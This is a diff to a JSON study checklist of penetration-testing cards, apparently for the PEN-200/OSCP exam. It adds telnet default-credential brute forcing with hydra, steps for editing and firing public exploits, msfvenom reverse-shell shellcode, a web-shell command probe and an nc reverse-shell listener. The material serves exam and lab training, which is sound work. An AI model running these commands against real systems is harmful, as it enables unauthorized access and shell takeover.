@@ -5049,7 +5049,7 @@
   "phase": "Standalone: Service Exploitation",
   "kind": "check",
   "env": "kali",
-  "title": "r-services exploitation - trust relationships without a password (512-514)",
+  "title": "r-services and telnet exploitation - trust and defaults without a password (512-514, 23)",
   "objective": "Find out whether this host trusts a username or a machine enough to let you in with no password at all.",
   "description": "rlogin, rsh and rexec authenticate on trust rather than a password. A .rhosts or hosts.equiv entry means the right username from the right host simply gets a shell.",
   "ports": [
@@ -5108,6 +5108,14 @@
   ],
   "priority": 18,
   "alternatives": [
+   {
+    "cmd": "nc -nv $IP 23",
+    "explanation": "Telnet is cleartext and banner-first: product and version for searchsploit, then admin:admin, root:root and the device defaults"
+   },
+   {
+    "cmd": "hydra -C /usr/share/seclists/Passwords/Default-Credentials/telnet-betterdefaultpasslist.txt -I telnet://$IP",
+    "explanation": "Default user:pass pairs for telnet, then a found password across the user list with -L users.txt -p"
+   },
    {
     "cmd": "nmap -Pn --script rlogin-brute,rexec-brute -p 512,513 $IP",
     "explanation": "When the trust is refused and enumeration gave you real usernames. There is no rsh-brute in this nmap"
@@ -12585,7 +12593,7 @@
  {
   "id": "v3-sa-25",
   "phase": "Standalone: Initial Access",
-  "title": "Searchsploit for known CVEs",
+  "title": "Public exploit — find it, read it, decide",
   "description": "Once you have service versions from nmap, search for public exploits. Searchsploit is offline (ExploitDB mirror) — always available during the exam.",
   "commands": [
    {
@@ -12628,7 +12636,7 @@
    }
   ],
   "kind": "check",
-  "objective": "Establish whether any service version you recorded has a public exploit you can actually use, before spending time on manual attacks.",
+  "objective": "Establish whether any service version you recorded has a public exploit you can actually use, before spending time on manual attacks. Module 13: the version comes from the banner, the footer or the page source; the exploit comes from searchsploit; the prerequisites decide whether it is yours yet.",
   "env": "kali",
   "prereqs": [
    {
@@ -12645,7 +12653,8 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "One or more exploits that match the product, version and platform - take the best into the compile-and-modify card. Record it in Evidence, then: Reverse shell generation & listeners."
+    "when": "One or more exploits match the product, version and platform. Record the EDB id in Evidence, then take the best one into the fix-and-fire workflow.",
+    "next": "v3-sa-27a"
    },
    {
     "set": "done_none",
@@ -12654,7 +12663,7 @@
    },
    {
     "set": "review",
-    "when": "Hits exist but the version or platform is ambiguous - read the source and confirm against the service before committing."
+    "when": "Hits exist but the version or platform is ambiguous, or the exploit needs a login you do not have yet - read the source and confirm against the service before committing. Default creds, then cewl, before any brute force."
    },
    {
     "set": "blocked",
@@ -12690,7 +12699,14 @@
     "note": "Needs searchmap."
    }
   ],
-  "install": "searchmap (used in three alternatives) is not a stock Kali package; install it before the exam. Searchsploit itself is stock and works offline."
+  "install": "searchmap (used in three alternatives) is not a stock Kali package; install it before the exam. Searchsploit itself is stock and works offline.",
+  "seeAlso": [
+   {
+    "id": "v3-sa-27a",
+    "title": "Public exploit — fix it, prove RCE, then shell",
+    "why": "the ordered workflow once you have chosen one"
+   }
+  ]
  },
  {
   "id": "v3-sa-26",
@@ -13002,24 +13018,24 @@
  {
   "id": "v3-sa-27a",
   "phase": "Standalone: Initial Access",
-  "title": "Compile & modify public exploits",
-  "description": "Exam machines often use slightly outdated software with known CVEs. You must find, modify, and compile public exploits.",
+  "title": "Public exploit — fix it, prove RCE, then shell",
+  "description": "The PEN-200 §13.4 and §14 flow in order: copy, read, change what the author hardcoded, watch it in Burp if it talks HTTP, compile for the right platform, dry-run, prove execution with the cheapest thing that works, and only then a reverse shell.",
   "commands": [
    {
-    "cmd": "searchsploit '<service name>' '<version>'",
-    "explanation": "Find the candidates. Search the product alone first, then narrow by version"
-   },
-   {
-    "cmd": "searchsploit -x '<EXPLOIT_ID>'",
-    "explanation": "Read it before anything else: hardcoded addresses, ports, offsets, URLs and the version range the author actually tested"
-   },
-   {
     "cmd": "searchsploit -m '<EXPLOIT_ID>'",
-    "explanation": "Copy it locally so your edits do not touch the mirror"
+    "explanation": "Step one: copy it into the working directory so your edits never touch the mirror"
    },
    {
-    "cmd": "gcc exploit.c -o exploit -lpthread",
-    "explanation": "Compile the C version. The flags vary per exploit - the comments at the top of the source usually state the exact line"
+    "cmd": "grep -nE 'RHOST|LHOST|HOST|PORT|http://|https://|ret|offset|buf|\\\\x' exploit.py",
+    "explanation": "Step two: read it. Every hardcoded address, port, path, return address and bad-character list is a line you will change. Published PoCs are sometimes destructive - know what it does before it runs"
+   },
+   {
+    "cmd": "sed -i \"s/RHOST = .*/RHOST = '$IP'/; s/LHOST = .*/LHOST = '<KALI_IP>'/\" exploit.py",
+    "explanation": "Step three: set target, callback and port. Python 2 syntax means 2to3 or a rewrite of print and urllib before it runs at all"
+   },
+   {
+    "cmd": "python3 exploit.py $IP '<PORT>'",
+    "explanation": "Step four: fire it with a listener already up. If it is a web exploit, run it through Burp first (next step) so a failure shows you the request, not a traceback"
    }
   ],
   "links": [
@@ -13049,7 +13065,7 @@
    }
   ],
   "kind": "check",
-  "objective": "Decide whether a public exploit for this service can be made to work here, and get it configured and compiled correctly before firing it.",
+  "objective": "Make one chosen public exploit work here: configured for this target, compiled for this platform, proven with a web shell or a single command before you spend a revert on a reverse shell.",
   "env": "kali",
   "prereqs": [
    {
@@ -13066,15 +13082,17 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Exploit ran and gave execution or a shell - stabilise it and record exactly which version of the exploit and which edits worked. Record it in Evidence."
+    "when": "Exploit ran and gave execution or a shell - stabilise it and record exactly which EDB id and which edits worked. Record it in Evidence, then local.txt.",
+    "next": "v3-sa-27p"
    },
    {
     "set": "done_none",
-    "when": "Exploit compiled, ran correctly and the target is simply not vulnerable - record it and move to another service."
+    "when": "Exploit compiled, ran correctly and the target is simply not vulnerable - record it and move to another service.",
+    "next": "v3-sa-25"
    },
    {
     "set": "review",
-    "when": "Runs but fails in a way that smells like configuration - wrong offsets, wrong path, wrong Python, wrong callback address. Fix one thing at a time. Come back after a foothold, a credential or a tunnel."
+    "when": "Runs but fails in a way that smells like configuration - wrong offsets, wrong path, wrong Python, wrong callback address. Run it through Burp and fix one thing at a time."
    },
    {
     "set": "blocked",
@@ -13083,27 +13101,45 @@
   ],
   "alternatives": [
    {
-    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST=<KALI_IP> LPORT=443 EXITFUNC=thread -f c -b \"\\x00\\x0a\\x0d\"",
-    "explanation": "EXITFUNC=thread keeps the exploited service alive instead of killing it as your shell exits - the difference between one shot and several"
-   },
-   {
-    "cmd": "sudo wine ./exploit.exe",
-    "explanation": "Run a cross-compiled Windows exploit on Kali first. Crashing your own wine is cheaper than burning a revert"
-   },
-   {
-    "cmd": "python3 exploit.py $IP '<PORT>'",
-    "explanation": "Run a Python exploit against the target",
-    "note": "The port argument here is a placeholder. Edit the script's own target, callback address and port variables as well as the arguments - many PoCs ignore argv for the callback."
+    "cmd": "sed -i \"s/requests\\.\\(get\\|post\\)(/requests.\\1(proxies={'http':'http:\\/\\/127.0.0.1:8080','https':'http:\\/\\/127.0.0.1:8080'},verify=False,/\" exploit.py",
+    "explanation": "Proxy a Python exploit through Burp so you can see why it fails - the mentor walkthroughs do this on every CVE exploit. Then fix the one thing the request shows is wrong"
    },
    {
     "cmd": "x86_64-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32",
-    "explanation": "Cross-compile a C exploit for a Windows target from Kali",
-    "note": "-lws2_32 links Winsock; other exploits need different libraries. Read the source's compile line first."
+    "explanation": "Cross-compile a C exploit for a Windows target. -lws2_32 is the winsock fix from §14.1; i686-w64-mingw32-gcc for a 32-bit target"
    },
    {
-    "cmd": "pip install -r requirements.txt 2>/dev/null; python3 exploit.py",
-    "explanation": "Install the exploit's Python dependencies, then run it",
-    "note": "Current Kali refuses pip into the system Python (externally-managed-environment). Use a venv or the distro package rather than forcing it."
+    "cmd": "gcc exploit.c -o exploit -lpthread",
+    "explanation": "Compile for a Linux target. The flags vary per exploit - the comments at the top of the source usually state the exact line"
+   },
+   {
+    "cmd": "msfvenom -p windows/shell_reverse_tcp LHOST='<KALI_IP>' LPORT=443 EXITFUNC=thread -f c -b \"\\x00\\x0a\\x0d\"",
+    "explanation": "Replace the author's shellcode with yours. EXITFUNC=thread keeps the service alive, and the bad characters are the ones the exploit comments list. Return address must exist on the target's OS"
+   },
+   {
+    "cmd": "sudo wine ./exploit.exe",
+    "explanation": "Dry-run a Windows exploit on Kali first. Crashing your own wine is cheaper than burning a revert"
+   },
+   {
+    "cmd": "curl -s \"http://$IP/shell.php?cmd=id\"",
+    "explanation": "Prove RCE with the cheapest thing that works - a web shell or a single command - before a reverse shell. Keep it simple: a working web shell is a foothold already"
+   },
+   {
+    "cmd": "nc -lvnp 443",
+    "explanation": "Only now the reverse shell: listener up, then the payload from the shells card. Then local.txt before anything else"
+   }
+  ],
+  "workflow": true,
+  "seeAlso": [
+   {
+    "id": "v3-sa-25",
+    "title": "Public exploit — find it, read it, decide",
+    "why": "choosing the exploit"
+   },
+   {
+    "id": "v3-sa-26",
+    "title": "Reverse shell generation & listeners",
+    "why": "the payload once RCE is proven"
    }
   ]
  },
